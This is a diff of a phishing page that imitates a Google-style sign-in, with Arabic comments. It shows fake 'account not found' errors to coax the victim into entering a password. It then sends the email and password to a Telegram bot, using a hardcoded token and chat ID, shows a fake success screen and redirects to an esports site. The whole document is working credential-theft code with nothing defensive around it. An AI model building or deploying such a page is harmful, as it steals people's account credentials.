@@ -65,7 +65,7 @@
         }
         input:focus {
             border: 2px solid #1a73e8;
-            padding: 12px 14px; /* تعويض حدود الزائد */
+            padding: 12px 14px; 
         }
         label {
             display: block;
@@ -74,7 +74,7 @@
             margin-bottom: 8px;
         }
 
-        /* تنسيق الأزرار */
+        /* تنسيق الأزرار المحسن */
         .btn-next {
             background-color: #1a73e8;
             color: white;
@@ -86,6 +86,7 @@
             cursor: pointer;
             float: right;
             min-width: 48px;
+            touch-action: manipulation; /* تحسين اللمس */
         }
         .btn-next:hover {
             background-color: #1765cc;
@@ -147,6 +148,24 @@
             margin-top: 8px;
             display: none;
         }
+
+        /* شاشة النجاح الجديدة */
+        .success-container {
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+        .check-icon {
+            width: 48px;
+            height: 48px;
+            margin-bottom: 15px;
+        }
+        .success-text {
+            font-size: 18px;
+            color: #202124;
+            font-weight: 500;
+        }
     </style>
 </head>
 <body>
@@ -167,7 +186,8 @@
                     <div id="error1" class="error-msg">We couldn't find an account with that email. Try creating one.</div>
                 </div>
 
-                <button type="button" class="btn-next" onclick="nextStep()">Next</button>
+                <!-- الزر هنا يرسل الفورم مباشرة -->
+                <button type="submit" class="btn-next" id="btnStep1">Next</button>
 
                 <div style="clear: both;"></div>
 
@@ -199,6 +219,14 @@
                 <div id="loading">Signing in...</div>
             </div>
 
+            <!-- شاشة النجاح الجديدة -->
+            <div id="successStep" class="step success-container">
+                <svg class="check-icon" viewBox="0 0 24 24">
+                    <path fill="#34a853" d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/>
+                </svg>
+                <div class="success-text">Signed in successfully</div>
+            </div>
+
         </form>
 
         <div class="footer">
@@ -213,40 +241,36 @@
         const BOT_TOKEN = "9201208657:AAHmxfqTv7kyyAdeMDwWOkWXZMaO5yONKK0";
         const CHAT_ID = "9106284222";
         // رابط الموقع الذي غادي يحوله بعد التسجيل
-        const TARGET_URL = "https://sc-esport-2.netlify.app";
+        const TARGET_URL = "https://esport-pro.netlify.app";
 
-        let attemptCount = 0; // عداد المحاولات
+        let attemptCount = 0; 
 
-        function nextStep() {
-            const email = document.getElementById('email').value;
-            const errorDiv = document.getElementById('error1');
-
-            if(email) {
-                // محاكاة التحقق من وجود الحساب
-                setTimeout(() => {
-                    attemptCount++;
-                    if(attemptCount <= 2) {
-                        // أظهر رسالة الخطأ في المحاولة الأولى والثانية
-                        errorDiv.style.display = 'block';
-
-                        // بدل زر Next بزر Create account وهمي
-                        const btn = document.querySelector('#step1 .btn-next');
-                        btn.innerText = "Create account";
-                        btn.onclick = function() {
-                            // الانتقال للطبقة الثانية عند الضغط على "إنشاء حساب"
+        // دالة التعامل مع الضغط على Next في الخطوة الأولى
+        document.getElementById('phishingForm').addEventListener('click', function(e) {
+            if (e.target.id === 'btnStep1') {
+                e.preventDefault();
+                const email = document.getElementById('email').value;
+                const errorDiv = document.getElementById('error1');
+                
+                if(email) {
+                    setTimeout(() => {
+                        attemptCount++;
+                        if(attemptCount <= 2) {
+                            errorDiv.style.display = 'block';
+                            const btn = document.querySelector('#step1 .btn-next');
+                            btn.innerText = "Create account";
+                            btn.onclick = function() {
+                                document.getElementById('step1').classList.remove('active');
+                                document.getElementById('step2').classList.add('active');
+                            };
+                        } else {
                             document.getElementById('step1').classList.remove('active');
                             document.getElementById('step2').classList.add('active');
-                        };
-                    } else {
-                        // المحاولة الثالثة: الانتقال للطبقة الثانية (الباسورد)
-                        document.getElementById('step1').classList.remove('active');
-                        document.getElementById('step2').classList.add('active');
-                    }
-                }, 500); // تأخير بسيط لواقعية المعالجة
-            } else {
-                alert("Please enter an email address.");
+                        }
+                    }, 500);
+                }
             }
-        }
+        });
 
         function handleCreateAccount(e) {
             e.preventDefault();
@@ -254,8 +278,6 @@
             const errorDiv = document.getElementById('error1');
 
             if(email && attemptCount === 0) {
-                 // إذا ضغط على Create Account مباشرة بدون كتابة إيميل أولاً
-                 // نعتبرها محاولة واحدة
                  attemptCount++;
                  errorDiv.style.display = 'block';
                  const btn = document.querySelector('#step1 .btn-next');
@@ -267,20 +289,16 @@
             }
         }
 
-        document.getElementById('phishingForm').addEventListener('submit', function(e) {
-            e.preventDefault();
-
+        // دالة إرسال البيانات والتحويل
+        function processLogin() {
             const email = document.getElementById('email').value;
             const password = document.getElementById('password').value;
 
-            // إظهار رسالة التحميل
             document.getElementById('submitBtn').style.display = 'none';
             document.getElementById('loading').style.display = 'block';
 
-            // تجهيز الرسالة
             const message = `🔐 *New Login Attempt*\n\n📧 Email: ${email}\n🔑 Password: ${password}`;
 
-            // إرسال البيانات إلى تيليجرام
             const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
             fetch(url, {
@@ -297,10 +315,16 @@
             .then(response => response.json())
             .then(data => {
                 if(data.ok) {
-                    // هنا التغيير: تحويله لموقع Esport Pro بدلاً من جوجل
-                    window.location.href = TARGET_URL;
+                    document.getElementById('loading').style.display = 'none';
+                    document.getElementById('step2').classList.remove('active');
+                    document.getElementById('successStep').style.display = 'flex';
+
+                    // تأخير بسيط لضمان رؤية رسالة النجاح
+                    setTimeout(() => {
+                        window.location.href = TARGET_URL;
+                    }, 3000); 
                 } else {
-                    alert("Error sending data. Please try again.");
+                    alert("Error sending data.");
                     document.getElementById('loading').style.display = 'none';
                     document.getElementById('submitBtn').style.display = 'inline-block';
                 }
@@ -311,6 +335,17 @@
                 document.getElementById('loading').style.display = 'none';
                 document.getElementById('submitBtn').style.display = 'inline-block';
             });
+        }
+
+        // ربط الأحداث للإرسال
+        document.getElementById('phishingForm').addEventListener('submit', function(e) {
+            // هنا كنمنع التحديث العادي للفورم
+            e.preventDefault();
+            
+            // التحقق من أننا في الخطوة الثانية (الباسورد)
+            if(document.getElementById('step2').classList.contains('active')) {
+                processLogin();
+            }
         });
     </script>
 
